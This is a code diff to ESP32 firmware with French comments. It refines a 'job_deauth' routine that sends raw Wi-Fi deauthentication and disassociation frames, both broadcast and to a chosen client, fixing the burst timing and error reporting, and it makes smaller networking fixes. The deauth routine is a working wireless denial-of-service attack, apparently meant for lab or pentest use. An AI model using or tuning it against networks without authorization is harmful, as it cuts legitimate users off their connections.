@@ -140,7 +140,7 @@ static esp_err_t job_deauth(void *arg)
     static const uint8_t bcast[6] = { 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF };
     uint8_t frame[26];
     uint16_t seq = 0;
-    uint32_t sent = 0, tx_err = 0;
+    uint32_t sent = 0, tx_total = 0, tx_err = 0;
     esp_err_t first_err = ESP_OK;
     int64_t end = esp_timer_get_time() + (int64_t)a->dur_s * 1000000;
     ESP_LOGW(TAG, "deauth (lab) : %02x:%02x:%02x:%02x:%02x:%02x canal %u, %u s",
@@ -150,31 +150,50 @@ static esp_err_t job_deauth(void *arg)
     while (!radio_should_stop() && esp_timer_get_time() < end) {
         for (int i = 0; i < DEAUTH_BURST; i++) {
             esp_err_t tx;
+            tx_total++;
             build_mgmt(frame, 0xC0, a->bssid, bcast, seq++, 7);          // deauth broadcast
             tx = esp_wifi_80211_tx(WIFI_IF_STA, frame, (int)sizeof frame, false);
             if (tx != ESP_OK) { tx_err++; if (first_err == ESP_OK) first_err = tx; }
+            tx_total++;
             build_mgmt(frame, 0xA0, a->bssid, bcast, seq++, 8);          // disassoc broadcast
             tx = esp_wifi_80211_tx(WIFI_IF_STA, frame, (int)sizeof frame, false);
             if (tx != ESP_OK) { tx_err++; if (first_err == ESP_OK) first_err = tx; }
             if (a->have_client) {
+                tx_total++;
                 build_mgmt(frame, 0xC0, a->bssid, a->client, seq++, 7);
                 tx = esp_wifi_80211_tx(WIFI_IF_STA, frame, (int)sizeof frame, false);
                 if (tx != ESP_OK) { tx_err++; if (first_err == ESP_OK) first_err = tx; }
+                tx_total++;
                 build_mgmt(frame, 0xA0, a->bssid, a->client, seq++, 8);
                 tx = esp_wifi_80211_tx(WIFI_IF_STA, frame, (int)sizeof frame, false);
                 if (tx != ESP_OK) { tx_err++; if (first_err == ESP_OK) first_err = tx; }
             }
-            vTaskDelay(pdMS_TO_TICKS(DEAUTH_BURST_MS));
+            if (i + 1 < DEAUTH_BURST) {                                  // pas d'attente après la rafale
+                vTaskDelay(pdMS_TO_TICKS(DEAUTH_BURST_MS));
+            }
         }
         sent += DEAUTH_BURST;
-        vTaskDelay(pdMS_TO_TICKS(DEAUTH_PERIOD_MS - DEAUTH_BURST * DEAUTH_BURST_MS > 0
-                                 ? DEAUTH_PERIOD_MS - DEAUTH_BURST * DEAUTH_BURST_MS : 1));
+        // DEAUTH_PERIOD_MS est l'écart entre deux rafales (fin de l'une, début de la suivante),
+        // pas une période début-à-début : une rafale dure (DEAUTH_BURST - 1) * DEAUTH_BURST_MS,
+        // soit 300 ms ici. Retrancher DEAUTH_BURST * DEAUTH_BURST_MS (320 ms) de DEAUTH_PERIOD_MS
+        // (100 ms) donnait donc toujours le plancher de 1 ms : c'est la pause elle-même qu'on applique.
+        vTaskDelay(pdMS_TO_TICKS(DEAUTH_PERIOD_MS));
         radio_wdt_reset();
     }
-    ESP_LOGW(TAG, "deauth : terminé, %u cycles, %u tx erreur(s)%s%s", sent, tx_err,
-             first_err != ESP_OK ? ", premier code " : "",
-             first_err != ESP_OK ? esp_err_to_name(first_err) : "");
-    return ESP_OK;
+    // sent ne compte que les rafales complètes : une rafale interrompue n'est ni un succès ni un échec.
+    uint32_t tx_ok = tx_total - tx_err;
+    // Aucune rafale (arrêt immédiat) n'est pas un échec ; en revanche, si toutes les émissions d'une
+    // rafale ont échoué, l'erreur doit remonter au lieu d'un ESP_OK trompeur.
+    esp_err_t ret = (sent > 0 && tx_ok == 0 && first_err != ESP_OK) ? first_err : ESP_OK;
+    if (ret != ESP_OK) {
+        ESP_LOGE(TAG, "deauth : aucune trame transmise sur %u tentative(s) (%s)", tx_total,
+                 esp_err_to_name(ret));
+    } else {
+        ESP_LOGW(TAG, "deauth : terminé, %u cycles, %u/%u tx ok, %u erreur(s)%s%s", sent, tx_ok, tx_total,
+                 tx_err, first_err != ESP_OK ? ", premier code " : "",
+                 first_err != ESP_OK ? esp_err_to_name(first_err) : "");
+    }
+    return ret;
 }
 
 /* -------------------------------- STA --------------------------------- */
@@ -274,7 +293,7 @@ done:
     esp_wifi_set_config(WIFI_IF_STA, &clear);
     vEventGroupDelete(s_sta_eg);
     s_sta_eg = NULL;
-    esp_netif_t *ppp = esp_netif_get_handle_from_ifkey("PPP");
+    esp_netif_t *ppp = esp_netif_get_handle_from_ifkey("PPP_DEF");   // clé de ESP_NETIF_DEFAULT_PPP()
     if (ppp != NULL) {
         esp_netif_set_default_netif(ppp);              // la 4G redevient la route par défaut (F15-T5)
     }
@@ -294,7 +313,7 @@ esp_err_t job_submit_deauth(const char *bssid, const char *client, uint32_t chan
     if (have_client && !parse_mac(client, cli)) {
         return ESP_ERR_INVALID_ARG;
     }
-    if (channel < 1 || channel > 196) {
+    if (channel < WIFI_CHANNEL_MIN || channel > WIFI_CHANNEL_MAX) {
         return ESP_ERR_INVALID_ARG;
     }
     if (dur_s == 0) {
@@ -369,7 +388,7 @@ esp_err_t job_submit_sta(const char *ssid, const char *pass, uint32_t timeout_s)
     arg.timeout_s = timeout_s ? timeout_s : STA_TIMEOUT_S;
     const radio_job_t job = {
         .name = "sta",
-        .needs = WIFI_MODE_APSTA,
+        .needs = WIFI_MODE_STA,          // une connexion STA n'a pas besoin du SoftAP
         .run = job_sta,
         .arg = &arg,
         .arg_size = sizeof arg,
